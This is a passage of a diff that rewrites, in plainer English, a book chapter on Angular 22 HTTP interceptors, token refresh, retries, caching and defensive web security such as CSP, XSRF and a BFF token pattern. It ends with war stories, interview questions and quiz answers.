+| **CSP + Trusted Types** | Block injected script and dangerous places | Every production app | Never too early: start in report-only mode | Catch what gets through | Problems with third-party code |
 | **XSRF + SameSite** | Stop forged cookie requests | Cookie-authenticated APIs | Bearer-only APIs | Built into Angular and ASP.NET Core | Useless against XSS |
 | **BFF** | Tokens never reach the browser | Default for browser apps | Serverless tools: MSAL | Nothing to steal, no CORS | Another service to run |
 
@@ -552,21 +632,21 @@ Finally, the **supply chain**. Popular npm packages have shipped malicious code 
 | `toPromise()`; subscribe in `ngOnInit`, unsubscribe in `ngOnDestroy` | `firstValueFrom()`; `httpResource`, `toSignal`, `takeUntilDestroyed` |
 | Tokens in `localStorage`, implicit flow | Code flow with PKCE; tokens in a BFF |
 
-React and Vue apps usually wrap `fetch` or use axios interceptors (axios has XSRF cookie and header options; plain `fetch` has none), add TanStack Query for reads, and must sanitise raw HTML themselves. Angular ships the client, the chain, XSRF support and the sanitiser in the box.
+React and Vue apps usually wrap `fetch` or use axios interceptors (axios has XSRF cookie and header options; plain `fetch` has none). They add TanStack Query for reads, and they must sanitise raw HTML themselves. Angular includes the client, the chain, XSRF support and the sanitiser.
 
-> **Mini-challenge:** Marketing wants the free-delivery threshold shown in the product page header, so a developer adds an `if (req.url.includes('/products/'))` branch to the cache interceptor to fetch the delivery threshold too. Interceptor, API service or `HttpContextToken`?
+> **Small test:** Marketing wants the free delivery limit shown at the top of the product page. So a developer adds an `if (req.url.includes('/products/'))` branch to the cache interceptor to also load the delivery limit. Should this be an interceptor, an API service or an `HttpContextToken`?
 
 <details><summary>Answer</summary>
 
-None of those three: it's an API service concern. Fetching extra data for one page is endpoint knowledge, so `ProductApi` (or the page) should request it. Interceptors stay cross-cutting; a URL check inside one is the smell the rule below describes.
+It belongs in an API service. Loading extra data for one page is knowledge about one endpoint, so `ProductApi` (or the page) should request it. Interceptors apply to all requests. A URL check inside one is the warning sign that the rule below describes.
 
 </details>
 
-> **How to choose:** Put cross-cutting, per-request policy in interceptors. Put knowledge of specific endpoints in typed API services. Put tokens on the server. If an interceptor needs an `if` for one URL, that knowledge is in the wrong place: give the call site an `HttpContextToken`.
+> **How to choose:** Put rules that apply to every request in interceptors. Put knowledge of specific endpoints in typed API services. Put tokens on the server. If an interceptor needs an `if` for one URL, the knowledge is in the wrong place: give the place that makes the call an `HttpContextToken`.
 
 ## The production code
 
-QuickCart's HTTP layer for Angular 22. File names use the CLI's v20+ style (`auth-interceptor.ts`); older projects use suffixes such as `.interceptor.ts` and `.component.ts`.
+This is QuickCart's HTTP layer for Angular 22. File names use the CLI's style from v20 (`auth-interceptor.ts`). Older projects use endings such as `.interceptor.ts` and `.component.ts`.
 
 **`src/app/core/http/http-context.ts`**
 
@@ -1020,7 +1100,7 @@ export class ProductApi {
 }
 ```
 
-**`src/app/catalog/product-page.ts`**: a read with `httpResource`, an error reference, and seller HTML bound only through the sanitiser.
+**`src/app/catalog/product-page.ts`**: a read with `httpResource`, an error reference number, and seller HTML shown only through the sanitiser.
 
 ```ts
 import { CurrencyPipe } from '@angular/common';
@@ -1056,60 +1136,60 @@ export class ProductPage {
 }
 ```
 
-> **Try this yourself:** Write a Vitest test with `provideHttpClientTesting()`: fire three `GET`s, flush a 401 to each with `HttpTestingController.match()`, then assert `expectOne('/auth/refresh')` (exactly one refresh) and that all three replays carry the new `Authorization` header. It's the best regression test you'll ever write for this interceptor ([Chapter 14](#ng-testing)).
+> **Try this yourself:** Write a Vitest test with `provideHttpClientTesting()`. Send three `GET`s, answer each with a 401 using `HttpTestingController.match()`, then assert `expectOne('/auth/refresh')` (exactly one refresh) and that all three repeated requests carry the new `Authorization` header. It is the best test you can write for this interceptor ([Chapter 14](#ng-testing)).
 
 ### A small BFF sketch
 
-The Admin BFF is Vivek's ASP.NET Core code, but it changes what Angular must do: **nothing token-related at all.** In outline (check the Microsoft.Identity.Web, YARP and antiforgery docs for your versions):
+The Admin BFF is Vivek's ASP.NET Core code. It changes what Angular must do: **nothing at all about tokens.** In short (check the Microsoft.Identity.Web, YARP and antiforgery docs for your versions):
 
-- **Sign-in:** `AddMicrosoftIdentityWebAppAuthentication(...)` runs the OIDC code flow with Entra ID; `EnableTokenAcquisitionToCallDownstreamApi()` with a distributed token cache keeps tokens **on the server**.
+- **Sign-in:** `AddMicrosoftIdentityWebAppAuthentication(...)` runs the OIDC code flow with Entra ID. `EnableTokenAcquisitionToCallDownstreamApi()` with a shared token cache keeps tokens **on the server**.
 - **Session cookie:** `HttpOnly`, `Secure`, `SameSite=Lax`, never `None`.
-- **Proxy:** YARP forwards `/api/*` to the real APIs, with a transform that acquires a token for the signed-in user and sets `Authorization`.
-- **XSRF:** `AddAntiforgery(o => o.HeaderName = "X-XSRF-TOKEN")`; `GET`s write the request token into a readable `XSRF-TOKEN` cookie, and writes failing `IsRequestValidAsync` are rejected.
-- **Same origin:** `MapFallbackToFile("index.html")` serves the Angular app; on Azure, a Static Web Apps linked backend or Front Door routing can put both behind one hostname ([Chapter 16](#ng-azure-deploy)).
+- **Proxy:** YARP (a .NET proxy library) passes `/api/*` on to the real APIs. A rule in it gets a token for the signed-in user and sets `Authorization`.
+- **XSRF:** `AddAntiforgery(o => o.HeaderName = "X-XSRF-TOKEN")`. `GET`s write the request token into a readable `XSRF-TOKEN` cookie, and writes that fail `IsRequestValidAsync` are rejected.
+- **Same origin:** `MapFallbackToFile("index.html")` serves the Angular app. On Azure, a linked backend in Static Web Apps or Front Door routing can put both behind one host name ([Chapter 16](#ng-azure-deploy)).
 
-Angular then needs no `AuthSession`, no refresh queue and no `Authorization` header. A 401 just means "sign in again", so API routes should answer 401 rather than redirect.
+Then Angular needs no `AuthSession`, no refresh queue and no `Authorization` header. A 401 just means "sign in again". So API routes should answer 401 and not redirect.
 
 ### Production guardrails
 
-- [ ] **One interceptor array**, ordered and commented: correlation, error, cache, retry, auth.
-- [ ] **No `withFetch()`** in v22 code; `withXhr()` only for upload progress.
-- [ ] **No tokens in `localStorage`**: memory for short-lived access tokens at most, a BFF cookie by default.
-- [ ] **Single-flight refresh** handles stragglers and refresh failure, with a test proving one refresh for N 401s.
-- [ ] **Tokens and `traceparent` only to first-party URLs**; one owner for `traceparent`; a reference on every user-facing error.
-- [ ] **Retries only for idempotent methods** and transient failures, with backoff, jitter, `Retry-After` and a cap.
+- [ ] **One interceptor array**, in order and with comments: tracking, error, cache, retry, auth.
+- [ ] **No `withFetch()`** in v22 code. Use `withXhr()` only for upload progress.
+- [ ] **No tokens in `localStorage`**: at most short-lived access tokens in memory, and a BFF cookie by default.
+- [ ] **Single-flight refresh** handles late answers and refresh failure, with a test that proves one refresh for N 401s.
+- [ ] **Send tokens and `traceparent` only to your own URLs.** One owner for `traceparent`, and a reference on every error that users see.
+- [ ] **Retry only idempotent methods** and temporary failures, with backoff, jitter, `Retry-After` and a maximum.
 - [ ] **A timeout on every request.**
-- [ ] **Caching is opt-in**, never for checkout prices or stock, and cleared on sign-out and language change.
-- [ ] **The transfer cache filters personal endpoints**; personal HTML is `Cache-Control: private, no-store`.
-- [ ] **No `bypassSecurityTrust...` on user content** (lint-enforced), no raw `innerHTML` writes, third-party widgets reviewed, and user HTML sanitised on the server too.
-- [ ] **CSP enforced** (nonce for SSR, hashes for static) after a report-only period; **Trusted Types** on Admin.
-- [ ] **Cookie-authenticated APIs** use `SameSite=Lax` or `Strict`, validated XSRF tokens and relative URLs.
-- [ ] **`npm ci` with a committed lockfile** and `npm audit` in CI.
+- [ ] **Caching is turned on per request**, never for checkout prices or stock, and cleared on sign-out and on language change.
+- [ ] **The transfer cache filters out personal endpoints.** Personal HTML is `Cache-Control: private, no-store`.
+- [ ] **No `bypassSecurityTrust...` on user content** (enforced by lint), no raw `innerHTML` writes, widgets from other companies are reviewed, and user HTML is also cleaned on the server.
+- [ ] **CSP is enforced** (a nonce for server rendering, hashes for static sites) after a report-only period. **Trusted Types** on Admin.
+- [ ] **APIs that log in with cookies** use `SameSite=Lax` or `Strict`, checked XSRF tokens and relative URLs.
+- [ ] **`npm ci` with a committed lockfile**, and `npm audit` in CI.
 
 ## War stories
 
-> **Production war story:** *The retry that placed two orders.* A well-known mobile-commerce pattern: an app retries every request on timeout. On a slow network `POST /orders` succeeds but the response is lost, so the app places a second order and customers see two charges. **Lesson:** retry only idempotent requests, and give unavoidable write retries an idempotency key. Yash's PR was blocked for exactly this, and he now explains the rule to new joiners.
+> **Production war story:** *The retry that placed two orders.* This is a well-known case in mobile shopping apps. An app retries every request when it times out. On a slow network, `POST /orders` succeeds but the response is lost. So the app places a second order, and customers see two charges. **Lesson:** retry only idempotent requests, and give write retries that you cannot avoid an idempotency key. Yash's pull request was blocked for exactly this, and he now explains the rule to new team members.
 
-> **Production war story:** *The correlation that vanished.* After QuickCart's v22 upgrade, Chetan sees browser dependency calls in Application Insights almost disappear. The browser SDK had been set up years ago to track XHR with fetch tracking off, and Angular now uses fetch by default. Nothing errored; telemetry just stopped. **Lesson:** after changing the HTTP backend, check telemetry settings and the network tab. QuickCart's own `traceparent` interceptor kept traces joined throughout, a good reason to own the first hop yourself.
+> **Production war story:** *The tracking that disappeared.* After QuickCart's upgrade to v22, Chetan sees that records of browser calls almost vanish from Application Insights. Years ago, the browser library had been set up to watch XHR with fetch watching turned off, and Angular now uses fetch by default. There was no error; the data just stopped. **Lesson:** after you change the HTTP backend, check the monitoring settings and the network tab. QuickCart's own `traceparent` interceptor kept traces joined the whole time. That is a good reason to own the first step yourself.
 
-> **Production war story:** *The cache that showed someone else's account.* During a holiday sale, a large online games store changed its caching configuration while fending off a traffic flood, and account pages with other people's details were served to the wrong visitors. **Lesson:** never cache personal data at a shared layer. In Angular SSR, filter personal endpoints out of the transfer cache and mark personal HTML `private, no-store`.
+> **Production war story:** *The cache that showed someone else's account.* During a holiday sale, a large online game shop changed its cache settings while it was fighting a flood of traffic. Account pages with other people's details were shown to the wrong visitors. **Lesson:** never cache personal data in a shared layer. In Angular server rendering, filter personal endpoints out of the transfer cache and mark personal HTML `private, no-store`.
 
 ## Interview corner
 
 **Q: In what order do functional interceptors run?**
-Array order on the way out, reverse on the way back. Wrapping concerns go first; per-attempt concerns (auth) go last so retries get fresh tokens. More in the [Tier 2 bank](#ng-interview-tier2).
+They run in array order on the way out, and in reverse order on the way back. Things that wrap everything go first. Things done on each try (auth) go last, so retries get new tokens. More in the [Tier 2 bank](#ng-interview-tier2).
 
 **Q: Twenty requests get a 401 at once. How do you avoid twenty refreshes?**
-Keep one in-flight refresh observable (`shareReplay` with `refCount: false`, cleared in `finalize`) for every caller, replay through `next()` with the new token, compare tokens to handle stragglers, and sign out if the refresh fails. A favourite live-coding task: see the [practical bank](#ng-interview-practical).
+Keep one running refresh observable (`shareReplay` with `refCount: false`, cleared in `finalize`) for every caller. Send the requests again through `next()` with the new token. Compare tokens to handle late answers, and sign the user out if the refresh fails. This is a popular live coding task: see the [practical bank](#ng-interview-practical).
 
 **Q: Where should a single-page app keep tokens?**
-Ideally nowhere: a BFF keeps them server-side and the browser holds an `HttpOnly`, `Secure`, `SameSite` cookie, protected by XSRF tokens. Otherwise, code flow with PKCE and short-lived access tokens in memory, never `localStorage`. See the [Tier 3 bank](#ng-interview-tier3).
+The best answer is nowhere in the browser: a BFF keeps them on the server, and the browser holds an `HttpOnly`, `Secure`, `SameSite` cookie, protected by XSRF tokens. If that is not possible, use code flow with PKCE and short-lived access tokens in memory, never `localStorage`. See the [Tier 3 bank](#ng-interview-tier3).
 
 **Q: Does Angular protect you from XSS automatically?**
-Mostly: interpolation escapes, and HTML, URL and resource-URL bindings are sanitised by context. But `bypassSecurityTrust...` turns it off, and `nativeElement.innerHTML`, `Renderer2.setProperty` and third-party widgets go around it. Add server sanitising, CSP and Trusted Types. See the [Tier 1 bank](#ng-interview-tier1).
+Mostly yes. Interpolation escapes, and HTML, URL and resource URL bindings are sanitised according to their context. But `bypassSecurityTrust...` turns this off, and `nativeElement.innerHTML`, `Renderer2.setProperty` and widgets from other companies skip it. Add cleaning on the server, CSP and Trusted Types. See the [Tier 1 bank](#ng-interview-tier1).
 
 **Q: When is it safe to retry an HTTP request?**
-When the method is idempotent (or has an idempotency key) *and* the failure is plausibly transient. Use exponential backoff with jitter, honour `Retry-After`, cap attempts, and retry in one layer only.
+When the method is idempotent (or has an idempotency key) *and* the failure is probably temporary. Use exponential backoff with jitter, respect `Retry-After`, limit the number of tries, and retry in one layer only.
 
 ## Check your understanding
 
@@ -1117,7 +1197,7 @@ When the method is idempotent (or has an idempotency key) *and* the failure is p
 
 <details><summary>Answer</summary>
 
-`auth`, because it's nearest the network. Each retry re-subscribes below `retry`, so `auth` runs again and stamps the newest token.
+`auth`, because it is closest to the network. Each retry subscribes again below `retry`, so `auth` runs again and adds the newest token.
 
 </details>
 
@@ -1125,7 +1205,7 @@ When the method is idempotent (or has an idempotency key) *and* the failure is p
 
 <details><summary>Answer</summary>
 
-One per tab. With two tabs, two refreshes race on the same rotating cookie and reuse detection can revoke the session; coordinate with a Web Lock, or use the BFF.
+One for each tab. With two tabs, two refreshes compete with the same cookie that changes on each use, and reuse detection can end the session. Coordinate with a Web Lock, or use the BFF.
 
 </details>
 
@@ -1133,7 +1213,7 @@ One per tab. With two tabs, two refreshes race on the same rotating cookie and r
 
 <details><summary>Answer</summary>
 
-No. The order may already exist. Only idempotent methods are retried here; a write needs an idempotency key and a deliberate retry at the call site.
+No. The order may already exist. Only idempotent methods are retried here. A write needs an idempotency key and a retry on purpose where the call is made.
 
 </details>
 
@@ -1141,7 +1221,7 @@ No. The order may already exist. Only idempotent methods are retried here; a wri
 
 <details><summary>Answer</summary>
 
-It gives up instead of retrying early, because 120 seconds is beyond its 5-second cap. The error interceptor shows a toast with a reference.
+It gives up and does not retry early, because 120 seconds is more than its 5-second limit. The error interceptor shows a message with a reference.
 
 </details>
 
@@ -1149,7 +1229,7 @@ It gives up instead of retrying early, because 120 seconds is beyond its 5-secon
 
 <details><summary>Answer</summary>
 
-The BFF. Admin has a server to host it, tokens never reach the browser, there's no CORS, and Angular's XSRF support works out of the box.
+The BFF. Admin has a server to run it, tokens never reach the browser, there is no CORS, and Angular's XSRF support works with no extra setup.
 
 </details>
 
@@ -1157,25 +1237,25 @@ The BFF. Admin has a server to host it, tokens never reach the browser, there's 
 
 <details><summary>Answer</summary>
 
-No. Script on your own origin can read the `XSRF-TOKEN` cookie and send the header. Fix the injection; CSP and Trusted Types limit the damage.
+No. A script on your own origin can read the `XSRF-TOKEN` cookie and send the header. Fix the injection. CSP and Trusted Types limit the damage.
 
 </details>
 
 ## Key takeaways
 
-1. **One chain, one array.** Interceptors run in array order out and in reverse back; order is architecture.
-2. **Fetch is the v22 default.** Delete `withFetch()`; use `withXhr()` only for upload progress.
-3. **`HttpContextToken` is the per-request switch** that never leaves the browser.
-4. **Refresh tokens single-flight**, handling stragglers and failure.
+1. **One chain, one array.** Interceptors run in array order on the way out and in reverse on the way back. The order is part of the design.
+2. **Fetch is the v22 default.** Delete `withFetch()`, and use `withXhr()` only for upload progress.
+3. **`HttpContextToken` is the setting for one request** that never leaves the browser.
+4. **Refresh tokens with single-flight**, and handle late answers and failure.
 5. **Errors need names and numbers**: one `ApiError` type, and a trace reference for every user.
-6. **Start the trace in the browser** with `traceparent`, first-party only.
-7. **Retry only what's safe to repeat**, with backoff, jitter, timeouts and one retry layer.
+6. **Start the trace in the browser** with `traceparent`, only to your own URLs.
+7. **Retry only what is safe to repeat**, with backoff, jitter, timeouts and one retry layer.
 8. **Cache on purpose**, and keep personal data out of shared caches and the transfer cache.
-9. **Angular sanitises; don't bypass it.** Sanitise on the server, then add CSP and Trusted Types.
-10. **XSRF protects cookies, and XSS beats XSRF.** Fix injection first.
-11. **The best token is one the browser never holds.** BFF by default; MSAL Angular when there's no server.
+9. **Angular sanitises; do not switch it off.** Clean on the server too, then add CSP and Trusted Types.
+10. **XSRF tokens protect cookies, and XSS beats XSRF protection.** Fix injection first.
+11. **The best token is one that the browser never holds.** Use a BFF by default, and MSAL Angular when there is no server.
 
-Next: the HTTP layer is solid, but the cart badge says 2, the cart page says 3 and the mini-cart says 1. On to [Chapter 10: State management architecture](#ng-state).
+Next: the HTTP layer is solid. But the cart badge says 2, the cart page says 3 and the mini-cart says 1. Go to [Chapter 10: State management architecture](#ng-state).
 
 ## Sources
 
